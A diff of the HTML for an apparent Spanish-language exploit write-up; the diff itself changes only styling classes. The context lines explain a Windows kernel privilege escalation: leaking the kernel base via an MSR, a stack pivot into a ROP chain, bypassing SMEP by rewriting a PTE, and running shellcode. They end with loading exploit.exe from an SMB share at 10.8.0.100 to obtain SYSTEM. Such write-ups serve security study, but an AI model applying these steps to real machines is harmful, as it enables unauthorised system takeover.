 <code><span class="ro">0: kd></span><span class="p"> bp nt + 0x386660
 
 </span><span class="ro">0: kd></span><span class="p"> g
@@ -1559,7 +1558,7 @@ fffff701`49a53100  63 b8 0a 9f 00 00 00 00                          c.......</sp
 </code></pre></div></div><br>
 
 <p class="plain-text">De esta forma ese espacio en memoria se considera memoria de kernel por lo que <code class="language-plaintext highlighter-rouge">SMEP</code> no deberia afectarnos ya que ni siquiera intentará hacer las comprobaciones.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0: kd></span><span class="p"> !pte poi(rsp)
                                            VA 000002934a620000
 PXE at FFFFF77BBDDEE028    PPE at FFFFF77BBDC05268    PDE at FFFFF77B80A4D298    PTE at FFFFF70149A53100
@@ -1568,7 +1567,7 @@ pfn 9f03b     ---DA--UWEV  pfn 9f03c     ---DA--UWEV  pfn 9f07b     ---DA--UWEV 
 </code></pre></div></div><br>
 
 <p class="plain-text">El exploit final obtiene la dirección base del kernel leyendo un registro <code class="language-plaintext highlighter-rouge">MSR</code>, luego ejecuta un stack pivot para ejecutar una cadena <code class="language-plaintext highlighter-rouge">rop</code> que evita <code class="language-plaintext highlighter-rouge">SMEP</code> modificando la <code class="language-plaintext highlighter-rouge">PTE</code> para convetirla en memoria de kernel, luego salta al shellcode que escribimos.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="o">#include </span><span class="s">&ltstdio.h>
 </span><span class="o">#include</span><span class="s"> &ltwindows.h>
 
@@ -1675,7 +1674,7 @@ pfn 9f03b     ---DA--UWEV  pfn 9f03c     ---DA--UWEV  pfn 9f07b     ---DA--UWEV 
 </code></pre></div></div><br>
 
 <p class="plain-text">Al estar en un proceso de baja integridad descargar el exploit compilado se vuelve complicado, lo que podemos hacer es cargarlo desde un recurso <code class="language-plaintext highlighter-rouge">smb</code>, al ejecutarlo nos convertimos en <code class="language-plaintext highlighter-rouge">nt authority\system</code> con el máximo nivel de integridad <code class="language-plaintext highlighter-rouge">system</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">C:\Windows\system32> </span><span class="am">\\10.8.0.100\user\exploit.exe</span><span class="p">
 Microsoft Windows [Version 10.0.20348.2402]
 (c) Microsoft Corporation. All rights reserved.
